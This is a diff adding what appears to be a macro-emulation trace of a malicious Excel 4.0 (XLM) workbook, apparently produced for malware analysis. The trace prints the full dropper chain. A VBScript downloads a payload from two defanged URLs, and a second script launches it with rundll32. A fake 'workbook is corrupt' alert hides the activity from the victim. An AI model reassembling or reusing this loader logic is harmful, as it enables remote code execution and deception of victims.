@@ -1,0 +1,32 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: ZqpC!F108
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: ZqpC!F108
+[... 2460 lines omitted ...]
+XLM:F127                                         , PartialEvaluation , WAIT(45000.0000231481+"00:00:01")
+[... 9861 lines omitted ...]
+XLM:F150                                         , HostAction        , FOPEN("C:\Users\Public\Documents\kfVOv[.]vbs",3)
+XLM:F151                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","d3Qg = ""hxxps[:]//amethystseas[.]com/k.php""\nrbqy06B = ""hxxps[:]//amethystwinds[.]com/k.php""")
+XLM:F152                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","AFNvv = Array(d3Qg,rbqy06B)")
+XLM:F153                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","Dim gJzXSxJf: Set gJzXSxJf = CreateObject(""MSXML2.ServerXMLHTTP.6.0"")")
+XLM:F154                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","Function wrBvYO(data):\ngJzXSxJf.setOption(2) = 13056")
+XLM:F155                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","gJzXSxJf.Open ""GET"",data,False")
+XLM:F156                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","gJzXSxJf.Send\nwrBvYO = gJzXSxJf.Status\nEnd Function\nFor Each oENvYO in AFNvv")
+XLM:F157                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","If wrBvYO(oENvYO) = 200 Then\nDim IYygA: Set IYygA = CreateObject(""ADODB.Stream"")")
+XLM:F158                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","IYygA.Open\nIYygA.Type = 1\nIYygA.Write gJzXSxJf.ResponseBody")
+XLM:F159                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","IYygA.SaveToFile ""C:\Users\Public\Documents\tAKyWL.txt"",2\nIYygA.Close")
+XLM:F160                                         , HostAction        , FWRITE("C:\Users\Public\Documents\kfVOv[.]vbs","Exit For\nEnd If\nNext")
+XLM:F161                                         , HostAction        , FCLOSE("C:\Users\Public\Documents\kfVOv[.]vbs")
+XLM:F162                                         , HostAction        , EXEC("ex[p]lorer[.]exe C:\Users\Public\Documents\kfVOv[.]vbs")
+XLM:F163                                         , FullEvaluation    , WHILE(ISERROR(FILES(p&"tAKyWL.txt"))) -> [false]
+XLM:F166                                         , HostAction        , FILE.DELETE("C:\Users\Public\Documents\kfVOv[.]vbs")
+XLM:F167                                         , PartialEvaluation , WAIT(45000.0000694444+"00:00:02")
+XLM:F168                                         , HostAction        , ALERT("The workbook cannot be opened or repaired by Microsoft Excel because it is corrupt.")
+XLM:F169                                         , HostAction        , FOPEN("C:\Users\Public\Documents\JU6nDt[.]vbs",3)
+XLM:F170                                         , HostAction        , FWRITE("C:\Users\Public\Documents\JU6nDt[.]vbs","Set lvKPBj = GetObject(""new:C08AFD90-F2A1-11D1-8455-00A0C91F3880"")")
+XLM:F171                                         , FullEvaluation    , SET.NAME(d,lvKPBj.Document.Application.ShellExecute "ru[n]dll32[.]exe",")
+XLM:F172                                         , HostAction        , FWRITE("C:\Users\Public\Documents\JU6nDt[.]vbs","lvKPBj.Document.Application.ShellExecute ""ru[n]dll32[.]exe"",""C:\Users\Public\Documents\tAKyWL.txt,DllRegisterServer"",""C:\Windows\System32"",Null,0")
+XLM:F173                                         , HostAction        , FCLOSE("C:\Users\Public\Documents\JU6nDt[.]vbs")
+XLM:F174                                         , PartialEvaluation , WAIT(45000.0000925926+"00:00:01")
+XLM:F175                                         , HostAction        , EXEC("ex[p]lorer[.]exe C:\Users\Public\Documents\JU6nDt[.]vbs")
+XLM:F176                                         , End               , CLOSE(FALSE)
